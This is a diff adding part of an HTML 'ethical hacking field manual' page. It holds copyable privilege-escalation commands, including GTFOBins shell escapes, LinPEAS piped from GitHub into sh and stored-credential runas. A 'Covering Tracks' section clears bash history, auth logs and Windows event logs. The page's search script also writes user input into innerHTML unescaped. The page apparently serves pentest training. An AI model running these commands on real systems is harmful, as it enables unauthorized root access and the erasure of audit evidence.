+<span class="fn">find</span> / <span class="flag">-perm</span> <span class="flag">-4000</span> <span class="flag">-type</span> f <span class="num">2</span>/dev/null  <span class="cm"># SUID binaries</span>
+<span class="fn">crontab</span> <span class="flag">-l</span> && <span class="fn">cat</span> /etc/crontab
+
+<span class="cm"># SUID exploitation (GTFOBins)</span>
+<span class="cm"># Example: find has SUID</span>
+<span class="fn">find</span> . <span class="flag">-exec</span> /bin/sh <span class="flag">-p</span> \; <span class="flag">-quit</span>
+
+<span class="cm"># sudo exploitation</span>
+<span class="cm"># If sudo vim: :!bash</span>
+<span class="cm"># If sudo awk: awk 'BEGIN {system("/bin/bash")}'</span>
+<span class="cm"># Reference: https://gtfobins.github.io</span>
+
+<span class="cm"># LinPEAS — automated enum</span>
+<span class="fn">curl</span> <span class="flag">-L</span> https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh
+
+<span class="cm"># LinEnum</span>
+<span class="fn">bash</span> linenum.sh</pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">🪟 Windows Privilege Escalation</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">CMD / PowerShell — Windows PrivEsc</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm">:: Basic system info</span>
+<span class="fn">whoami</span> /all
+<span class="fn">systeminfo</span>
+<span class="fn">net user</span> && <span class="fn">net localgroup administrators</span>
+
+<span class="cm">:: Check unquoted service paths</span>
+<span class="fn">wmic</span> service get name,displayname,pathname,startmode | findstr /i <span class="str">"auto"</span> | findstr /i /v <span class="str">"c:\windows"</span>
+
+<span class="cm">:: AlwaysInstallElevated check</span>
+<span class="fn">reg</span> query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+<span class="fn">reg</span> query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+
+<span class="cm">:: Stored credentials</span>
+<span class="fn">cmdkey</span> /list
+<span class="fn">runas</span> /savecred /user:admin cmd.exe
+
+<span class="cm"># WinPEAS (PowerShell)</span>
+<span class="fn">Invoke-WebRequest</span> <span class="flag">-Uri</span> <span class="str">"https://github.com/.../winPEAS.exe"</span> <span class="flag">-OutFile</span> winpeas.exe
+.\winpeas.exe</pre></div>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+  <div class="section-card">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🛡️</div>
+        <div>
+          <div class="section-title">Covering Tracks</div>
+          <div class="section-subtitle">Log clearing and anti-forensics (authorized engagements)</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-yellow">OPSEC</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <div class="topic-title">🗑️ Log Management</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — Linux Log Clearing</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># View auth logs</span>
+<span class="fn">cat</span> /var/log/auth.log
+<span class="fn">last</span>             <span class="cm"># Login history</span>
+<span class="fn">lastb</span>            <span class="cm"># Failed logins</span>
+
+<span class="cm"># Clear bash history</span>
+<span class="fn">history</span> <span class="flag">-c</span> && history <span class="flag">-w</span>
+<span class="fn">unset</span> HISTFILE
+
+<span class="cm"># Clear specific log entries</span>
+<span class="fn">sed</span> <span class="flag">-i</span> <span class="str">'/attacker_ip/d'</span> /var/log/auth.log
+
+<span class="cm">:: Windows — clear event logs</span>
+<span class="fn">wevtutil</span> cl System
+<span class="fn">wevtutil</span> cl Security
+<span class="fn">wevtutil</span> cl Application
+<span class="cm">:: Or via Meterpreter: run clearlogs</span></pre></div>
+        </div>
+        <div class="info-box info-warn">
+          <span class="info-box-icon">⚠️</span>
+          <div><b>Note for reports:</b> Always document what you cleared and restore system integrity. During real engagements, discuss artifact removal with the client beforehand.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== TOOLS ===== -->
+<div class="tab-content" id="tab-tools">
+
+  <div class="section-card open">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🧰</div>
+        <div>
+          <div class="section-title">Essential Toolkit</div>
+          <div class="section-subtitle">Tools every ethical hacker should master</div>
+        </div>
+      </div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <div class="topic-title">🔍 Reconnaissance</div>
+        <div class="tool-grid">
+          <div class="tool-card"><div class="tool-name">Nmap</div><div class="tool-desc">Port scanning, service detection, NSE scripting engine</div></div>
+          <div class="tool-card"><div class="tool-name">theHarvester</div><div class="tool-desc">Email, subdomain & IP gathering from OSINT sources</div></div>
+          <div class="tool-card"><div class="tool-name">Maltego</div><div class="tool-desc">Visual OSINT & link analysis with transforms</div></div>
+          <div class="tool-card"><div class="tool-name">Recon-ng</div><div class="tool-desc">Modular web recon framework — like Metasploit for OSINT</div></div>
+          <div class="tool-card"><div class="tool-name">Subfinder</div><div class="tool-desc">Fast passive subdomain discovery tool</div></div>
+          <div class="tool-card"><div class="tool-name">Amass</div><div class="tool-desc">In-depth DNS enumeration and network mapping</div></div>
+        </div>
+      </div>
+      <div class="topic">
+        <div class="topic-title">💥 Exploitation</div>
+        <div class="tool-grid">
+          <div class="tool-card"><div class="tool-name">Metasploit</div><div class="tool-desc">Full exploitation framework with 2000+ modules</div></div>
+          <div class="tool-card"><div class="tool-name">SQLMap</div><div class="tool-desc">Automated SQL injection detection and exploitation</div></div>
+          <div class="tool-card"><div class="tool-name">BeEF</div><div class="tool-desc">Browser Exploitation Framework — XSS command & control</div></div>
+          <div class="tool-card"><div class="tool-name">Searchsploit</div><div class="tool-desc">Offline Exploit-DB search — find CVE exploits</div></div>
+          <div class="tool-card"><div class="tool-name">Exploit-DB</div><div class="tool-desc">Public exploit database — exploits.db.com</div></div>
+          <div class="tool-card"><div class="tool-name">Cobalt Strike</div><div class="tool-desc">Commercial red team C2 framework</div></div>
+        </div>
+      </div>
+      <div class="topic">
+        <div class="topic-title">🌐 Web Application</div>
+        <div class="tool-grid">
+          <div class="tool-card"><div class="tool-name">Burp Suite</div><div class="tool-desc">Intercept proxy, scanner, intruder — web app standard</div></div>
+          <div class="tool-card"><div class="tool-name">OWASP ZAP</div><div class="tool-desc">Free, open-source web app scanner by OWASP</div></div>
+          <div class="tool-card"><div class="tool-name">Nikto</div><div class="tool-desc">Web server scanner for misconfigs and known vulns</div></div>
+          <div class="tool-card"><div class="tool-name">Gobuster</div><div class="tool-desc">Directory/file/DNS brute-forcing tool</div></div>
+          <div class="tool-card"><div class="tool-name">Feroxbuster</div><div class="tool-desc">Recursive content discovery with Rust speed</div></div>
+          <div class="tool-card"><div class="tool-name">WPScan</div><div class="tool-desc">WordPress vulnerability scanner</div></div>
+        </div>
+      </div>
+      <div class="topic">
+        <div class="topic-title">🔐 Password & Wireless</div>
+        <div class="tool-grid">
+          <div class="tool-card"><div class="tool-name">Hashcat</div><div class="tool-desc">GPU-accelerated hash cracker — fastest available</div></div>
+          <div class="tool-card"><div class="tool-name">John the Ripper</div><div class="tool-desc">Password cracker with auto hash detection</div></div>
+          <div class="tool-card"><div class="tool-name">Hydra</div><div class="tool-desc">Online brute force — SSH, FTP, HTTP, RDP and more</div></div>
+          <div class="tool-card"><div class="tool-name">Aircrack-ng</div><div class="tool-desc">802.11 WEP/WPA/WPA2 cracking suite</div></div>
+          <div class="tool-card"><div class="tool-name">Responder</div><div class="tool-desc">LLMNR/NBT-NS poisoner — capture NTLMv2 hashes</div></div>
+          <div class="tool-card"><div class="tool-name">Mimikatz</div><div class="tool-desc">Windows credentials extraction and pass-the-hash</div></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="section-card">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">📚</div>
+        <div>
+          <div class="section-title">References & Resources</div>
+          <div class="section-subtitle">The best learning platforms and databases</div>
+        </div>
+      </div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <table class="ref-table">
+          <thead><tr><th>Resource</th><th>Description</th><th>URL</th></tr></thead>
+          <tbody>
+            <tr><td>HackTheBox</td><td>Hands-on vulnerable machines & labs</td><td style="color:var(--accent)">hackthebox.com</td></tr>
+            <tr><td>TryHackMe</td><td>Guided learning paths — great for beginners</td><td style="color:var(--accent)">tryhackme.com</td></tr>
+            <tr><td>PortSwigger Academy</td><td>Free web app security labs by Burp Suite creators</td><td style="color:var(--accent)">portswigger.net/web-security</td></tr>
+            <tr><td>Exploit-DB</td><td>Exploit archive + Google Hacking Database</td><td style="color:var(--accent)">exploit-db.com</td></tr>
+            <tr><td>GTFOBins</td><td>Unix binary exploit tricks for privesc</td><td style="color:var(--accent)">gtfobins.github.io</td></tr>
+            <tr><td>LOLBAS</td><td>Living Off The Land Binaries (Windows)</td><td style="color:var(--accent)">lolbas-project.github.io</td></tr>
+            <tr><td>CVE Details</td><td>CVE database with CVSS scores</td><td style="color:var(--accent)">cvedetails.com</td></tr>
+            <tr><td>OWASP</td><td>Top 10 web vulnerabilities & testing guide</td><td style="color:var(--accent)">owasp.org</td></tr>
+            <tr><td>PayloadsAllTheThings</td><td>Payload collection for every vulnerability type</td><td style="color:var(--accent)">github.com/swisskyrepo</td></tr>
+            <tr><td>HackTricks</td><td>Comprehensive pentest notes & techniques</td><td style="color:var(--accent)">book.hacktricks.xyz</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+  </div>
+</div>
+
+</main>
+
+<footer class="footer">
+  <span>// ETH</span>HACK FIELD MANUAL — FOR AUTHORIZED USE ONLY <span>&#x2665;</span> SSK-BLUM
+</footer>
+
+<script>
+// Tab switching
+function switchTab(name) {
+  document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+  document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+  document.getElementById('tab-' + name).classList.add('active');
+  event.currentTarget.classList.add('active');
+  document.getElementById('searchResults').classList.remove('show');
+  document.getElementById('searchInput').value = '';
+}
+
+// Collapsible sections
+function toggleSection(header) {
+  header.parentElement.classList.toggle('open');
+}
+
+// Copy code
+function copyCode(btn) {
+  const pre = btn.closest('.code-block').querySelector('pre');
+  const text = pre.innerText;
+  navigator.clipboard.writeText(text).then(() => {
+    btn.textContent = 'COPIED!';
+    btn.classList.add('copied');
+    setTimeout(() => { btn.textContent = 'COPY'; btn.classList.remove('copied'); }, 2000);
+  });
+}
+
+// Search
+const searchData = [];
+
+document.querySelectorAll('.topic').forEach(topic => {
+  const title = topic.querySelector('.topic-title')?.textContent || '';
+  const desc = topic.querySelector('.topic-desc')?.textContent || '';
+  const codes = Array.from(topic.querySelectorAll('pre')).map(p => p.innerText).join('\n');
+  const section = topic.closest('.section-card')?.querySelector('.section-title')?.textContent || '';
+  searchData.push({ title, desc, codes, section, el: topic });
+});
+
+document.getElementById('searchInput').addEventListener('input', function() {
+  const q = this.value.toLowerCase().trim();
+  const resultsDiv = document.getElementById('searchResults');
+
+  if (!q) {
+    resultsDiv.classList.remove('show');
+    document.querySelectorAll('.tab-content').forEach(t => {
+      if (t.id === 'tab-overview') t.classList.add('active');
+      else t.classList.remove('active');
+    });
+    document.querySelectorAll('.tab-btn')[0].classList.add('active');
+    return;
+  }
+
+  // Hide tabs content, show search results
+  document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+
+  const matches = searchData.filter(d =>
+    d.title.toLowerCase().includes(q) ||
+    d.desc.toLowerCase().includes(q) ||
+    d.codes.toLowerCase().includes(q) ||
+    d.section.toLowerCase().includes(q)
+  );
+
+  if (matches.length === 0) {
+    resultsDiv.innerHTML = '<div class="no-results">// NO RESULTS FOUND FOR "' + q.toUpperCase() + '"</div>';
+  } else {
+    resultsDiv.innerHTML = matches.map(m => `
+      <div class="section-card" style="margin-bottom:12px">
+        <div class="section-header" style="cursor:default">
+          <div class="section-left">
+            <div>
+              <div class="section-title">${m.title}</div>
+              <div class="section-subtitle">${m.section}</div>
+            </div>
+          </div>
+        </div>
+        <div class="section-body" style="display:block">
+          <div class="topic">${m.el.innerHTML}</div>
+        </div>
+      </div>
+    `).join('');
+    // Re-bind copy buttons in results
+    resultsDiv.querySelectorAll('.copy-btn').forEach(btn => {
+      btn.onclick = function() { copyCode(this); };
+    });
+  }
+
+  resultsDiv.classList.add('show');
+});
+</script>
+</body>
+</html>
